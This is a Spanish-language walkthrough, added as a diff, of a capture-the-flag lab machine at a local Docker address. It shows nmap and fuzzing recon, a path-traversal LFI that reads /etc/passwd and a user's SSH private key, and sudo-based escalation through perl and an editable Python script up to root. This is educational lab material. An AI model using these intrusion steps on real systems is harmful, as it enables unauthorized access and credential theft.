@@ -1,0 +1,74 @@
+172.17.0.2
+
+1. Reconocimiento:
+
+- NMAP:
+	nmap -sC -sV 172.17.0.2
+	
+	Como no encontramos informacion importante de algun servicio publicado con una version vulnerable
+	intentamos hacer fuzzing web.
+
+- GOBUSTER:
+	1. Intentamos decubrir directorios ocultos
+		
+		gobuster dir -u http://172.17.0.2 -w /usr/share/wordlists/dirb/common.txt -x php,html,js,txt,css
+
+		No encuentro ningun directorio que llame la atencion.
+	
+	2. Intentamos descubrir parametros que permitan una respuesta, filtrando por la cantidad de bytes (--hh)
+		
+		wfuzz -c --hc 404 --hh 2596 -w SeclistsWebContent.txt -u "http://172.17.0.2?FUZZ=test"
+
+		Una vez que descubro algun parametro (en este caso, descubro el parametro secret) 
+		puedo intentar un LFI (Local File Intrusion)
+
+2. Explotacion
+
+- LFI
+	Intento una explotacion LFI (Local file intrusion), accediendo al etc/passwd para descubrir usuarios en 
+	el sistema
+
+	curl http://172.17.0.2/?secret=../../../etc/passwd
+
+	Descubro a parte del usuario root, los usuarios vaxei y luisillo
+
+	Pruebo si alguno tiene una clave privada publica mediante el archivo id_rsa.
+
+	curl http://172.17.0.2/?secret=/home/vaxei/.ssh/id_rsa -> Lo consigo para el usuario vaxei.
+
+	Guardo la respuesta, cambio los permisos a lectura y escritura (600) y me logueo al equipo 
+	utilizando la clave ssh.
+	
+	chmod 600 id_rsa 
+	ssh -i id_rsa vaxei@172.17.0.2
+
+- Como obtener el root (escalada de privilegios lateral)
+
+	1. Ver los directorios sobre los que tiene permisos de ejecutar comandos sin contrasenia, o permiso adicional
+
+	sudo -l -> (luisillo) NOPASSWD: /usr/bin/perl
+
+	Veo que puedo utilizar el comando perl con el usuario luisillo sin necesidad de pass
+
+	2. Busco en GTFOBins si existe alguna forma para obtener acceso a la shell, o acceder al otro usuario
+
+	Encuentro el siguiente comando para obtener acceso a la shell -> perl -e 'exec "/bin/sh";'
+
+	Ejecuto el comando como el otro usuario -> sudo -u luisillo perl -e 'exec "/bin/sh";'
+
+	3. Verifico sobre que directorios tengo permiso
+
+	Como ya accedi a la shell del user luisillo
+
+	Ejecuto sudo -l -> (ALL) NOPASSWD: /usr/bin/python3 /opt/paw.py
+
+	Aprovecho esto, modifico el archivo para acceder a la bash del root mediante sudo. -> 
+	
+	import os 
+	os.system("/bin/bash")
+
+	ejecuto sudo /usr/bin/python3 /opt/paw.py
+
+	obteniendo acceso al root
+
+
